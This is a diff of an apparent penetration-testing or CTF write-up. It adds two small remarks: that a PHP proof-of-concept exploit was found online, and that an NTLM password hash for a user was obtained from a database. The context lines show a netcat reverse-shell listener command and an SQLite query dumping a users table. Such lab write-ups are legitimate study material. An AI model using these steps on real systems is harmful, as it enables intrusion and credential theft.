@@ -90,7 +90,7 @@ I set up a **netcat listener**:
 nc -lvnp 4444
 ```
 
-Then executed the exploit code (PHP PoC):  
+Then executed the exploit code (PHP PoC) that I found online:  
 
 ```php
 <?php
@@ -298,6 +298,7 @@ users
 sqlite> SELECT * FROM users;
 ```
 
+Obtained password NTLM hash from the databse for user marco.
 Dumping credentials revealed:  
 
 ```
